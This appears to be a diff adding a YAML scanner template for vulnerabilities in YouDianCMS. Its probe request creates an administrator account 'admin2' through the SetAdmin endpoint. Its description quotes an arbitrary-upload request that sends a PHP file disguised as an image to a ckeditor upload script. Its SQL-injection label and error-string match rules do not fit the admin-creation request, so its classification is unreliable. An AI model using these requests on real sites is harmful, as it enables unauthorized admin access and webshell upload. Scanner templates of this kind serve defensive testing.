@@ -1,0 +1,154 @@
+Id:
+VulnIde: 'vuln-Tss-19781'
+Name: 'YouDianCMS友点系统漏洞合集'
+CVEId: ''
+PrivilegeVuln: 0
+Enabled: true
+Level: high
+RequestConfigs:
+  - Method: POST
+    Url: '/index.php/Admin/member/SetAdmin'
+    Headers: |-
+      Content-Type: multipart/form-data; boundary=----WebKitFormBoundaryxSRzg4Lt1bzJyrqr
+      Accept: text/html,application/xhtml+xml,application/xml;q=0.9,image/avif,image/webp,image/apng,*/*;q=0.8,application/signed-exchange;v=b3;q=0.7
+      Cookie: ajs_anonymous_id=f22f8860-0882-4501-ac59-d541373cfacc; ajs_user_id=7052de16e0cf5c6ff476e7b3e592cb259331a467; PHPSESSID=i6omf842qvaa6clbooe0ttktc5
+      User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/70.0.3538.77 Safari/537.36
+    PostData: |-
+      ------WebKitFormBoundaryxSRzg4Lt1bzJyrqr
+      Content-Disposition: form-data; name="NowPage"
+      1
+      ------WebKitFormBoundaryxSRzg4Lt1bzJyrqr
+      Content-Disposition: form-data; name="dlgMemberID"
+      2
+      ------WebKitFormBoundaryxSRzg4Lt1bzJyrqr
+      Content-Disposition: form-data; name="dlgAdminName"
+      admin2
+      ------WebKitFormBoundaryxSRzg4Lt1bzJyrqr
+      Content-Disposition: form-data; name="dlgAdminGroupID"
+      1
+      ------WebKitFormBoundaryxSRzg4Lt1bzJyrqr
+      Content-Disposition: form-data; name="pwd3"
+      Admin123456
+      ------WebKitFormBoundaryxSRzg4Lt1bzJyrqr
+      Content-Disposition: form-data; name="pwd4"
+      Admin123456
+      ------WebKitFormBoundaryxSRzg4Lt1bzJyrqr
+      Content-Disposition: form-data; name="__hash__"
+      24982b0d920e656b633764d3a2558895_3ffae5121575f72fa21d87a52342b47d
+      ------WebKitFormBoundaryxSRzg4Lt1bzJyrqr--
+    Remark: '语料原始请求（已归一化：去掉硬编码主机与浏览器噪声头）'
+MatchRules:
+  - MatchType: text
+    ResponseIndex: -100
+    Target: body
+    Condition: contains_any
+    Content: |-
+      SQL syntax
+      mysql_fetch
+      ORA-01756
+      ORA-00933
+      ORA-00921
+      syntax error at or near
+      Microsoft OLE DB
+      Unclosed quotation mark
+      SQLite3::
+      You have an error in your SQL syntax
+      XPATH syntax error
+      PostgreSQL
+      pg_query()
+      Warning: mysqli
+      System.Data.SqlClient
+TestDepth: single-domain
+Verification: unverified
+Confidence: 65
+Author: TestSecScan
+CweId: 'CWE-89'
+CvssScore: '8.6'
+CvssVector: ""
+AffectedProducts: '语料未标注具体版本（见 References 原链接）'
+Description: |-
+  【语料描述】YouDianCMS友点系统漏洞合集
+  
+  【复现要点（语料节选）】
+  %3Ch1%3EYouDianCMS友点系统漏洞合集%3C/h1%3E
+  %3Cp%3E原创 小白菜安全 小白菜安全 2024-02-23 17:30%3C/p%3E
+  %3Cp%3E%3Cstrong%3E免责声明%3C/strong%3E%3C/p%3E
+  %3Cp%3E该公众号主要是分享互联网上公开的一些漏洞poc和工具，%3Cbr%3E
+  利用本公众号所提供的信息而造成的任何直接或者间接的后果及损失，均由使用者本人负责，本公众号及作者不为此承担任何责任，一旦造成后果请自行承担！如果本公众号分享导致的侵权行为请告知，我们会立即删除并道歉。%3C/p%3E
+  %3Cp%3E%3Cimg src="/ueditor/php/upload/image/20250428/1745843449715973.png" alt="image"%3E%3C/p%3E
+  %3Cp%3E%3Cstrong%3E漏洞影响范围%3C/strong%3E%3C/p%3E
+  %3Cp%3E%3Cimg src="/ueditor/php/upload/image/20250428/1745843450794074.png" alt="image"%3E%3C/p%3E
+  %3Ch1%3E 漏洞复现%3C/h1%3E
+  %3Cp%3E%3Cstrong%3E1.image_upload接口任意文件上传%3C/strong%3E%3C/p%3E
+  %3Cpre class="brush:bash;toolbar:false"%3EPOST /Public/ckeditor/plugins/multiimage/dialogs/image_upload.php HTTP/2
+  Host:
+  Content-Type: multipart/form-data;boundary=----WebKitFormBoundarydAPjrmyKewWuf59H
+  User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/83.0.4103.116 Safari/537.36
+  Content-Length: 227
+  ------WebKitFormBoundarydAPjrmyKewWuf59H
+  Content-Disposition: form-data; name="files"; filename="c.php"
+  Content-Type: image/jpg
+  123
+  ------WebKitFormBoundarydAPjrmyKewWuf59H--
+  %3C/pre%3E
+  %3Cp%3E返回这样的信息就代表漏洞存在：%3C/p%3E
+  %3Cp%3E{"result":"200
+  
+  【判定依据】注入 payload 使数据库报错，响应体出现数据库报错特征即判定。
+  【语料来源】xsssql（xsssql/aid-51677）
+Solution: |-
+  使用参数化查询/预编译语句，严格过滤拼接输入；最小化数据库账户权限；关闭详细错误回显。
+AddTime: 2026-11-14T00:00:00+08:00
+References: |-
+  语料原文站内链接 https://poc.xsssql.com/index.php?aid=151677
+  https://github.com/gelusus/wxvl
+  https://poc.xsssql.com/ueditor/php/upload/image/20250428/1745843449715973.png
+  https://poc.xsssql.com/ueditor/php/upload/image/20250428/1745843450794074.png
+  https://poc.xsssql.com/ueditor/php/upload/image/20250428/1745843450100624.png
+PocType: yaml
+PocNum: 1
+Hash: ""
+DefaultLanguage: cn
+Languages:
+  cn:
+    Name: YouDianCMS友点系统漏洞合集
+    Description: |
+      【语料描述】YouDianCMS友点系统漏洞合集
+      
+      【复现要点（语料节选）】
+      %3Ch1%3EYouDianCMS友点系统漏洞合集%3C/h1%3E
+      %3Cp%3E原创 小白菜安全 小白菜安全 2024-02-23 17:30%3C/p%3E
+      %3Cp%3E%3Cstrong%3E免责声明%3C/strong%3E%3C/p%3E
+      %3Cp%3E该公众号主要是分享互联网上公开的一些漏洞poc和工具，%3Cbr%3E
+      利用本公众号所提供的信息而造成的任何直接或者间接的后果及损失，均由使用者本人负责，本公众号及作者不为此承担任何责任，一旦造成后果请自行承担！如果本公众号分享导致的侵权行为请告知，我们会立即删除并道歉。%3C/p%3E
+      %3Cp%3E%3Cimg src="/ueditor/php/upload/image/20250428/1745843449715973.png" alt="image"%3E%3C/p%3E
+      %3Cp%3E%3Cstrong%3E漏洞影响范围%3C/strong%3E%3C/p%3E
+      %3Cp%3E%3Cimg src="/ueditor/php/upload/image/20250428/1745843450794074.png" alt="image"%3E%3C/p%3E
+      %3Ch1%3E 漏洞复现%3C/h1%3E
+      %3Cp%3E%3Cstrong%3E1.image_upload接口任意文件上传%3C/strong%3E%3C/p%3E
+      %3Cpre class="brush:bash;toolbar:false"%3EPOST /Public/ckeditor/plugins/multiimage/dialogs/image_upload.php HTTP/2
+      Host:
+      Content-Type: multipart/form-data;boundary=----WebKitFormBoundarydAPjrmyKewWuf59H
+      User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/83.0.4103.116 Safari/537.36
+      Content-Length: 227
+      ------WebKitFormBoundarydAPjrmyKewWuf59H
+      Content-Disposition: form-data; name="files"; filename="c.php"
+      Content-Type: image/jpg
+      123
+      ------WebKitFormBoundarydAPjrmyKewWuf59H--
+      %3C/pre%3E
+      %3Cp%3E返回这样的信息就代表漏洞存在：%3C/p%3E
+      %3Cp%3E{"result":"200
+      
+      【判定依据】注入 payload 使数据库报错，响应体出现数据库报错特征即判定。
+      【语料来源】xsssql（xsssql/aid-51677）
+    Solution: |
+      使用参数化查询/预编译语句，严格过滤拼接输入；最小化数据库账户权限；关闭详细错误回显。
+    AffectedProducts: 语料未标注具体版本（见 References 原链接）
+  en:
+    Name: SQL Injection (xsssql aid-51677)
+    Description: |
+      [Corpus] SQL Injection in the component described by the article (aid-51677). Probe request(s) are normalized from the original PoC in the corpus; a match indicates the vulnerability pattern is reproducible on the target. See the Chinese block for the full corpus excerpt and source.
+    Solution: |
+      Use parameterized queries / prepared statements and strictly validate user input; apply least-privilege DB accounts; disable verbose error output.
+    AffectedProducts: ""
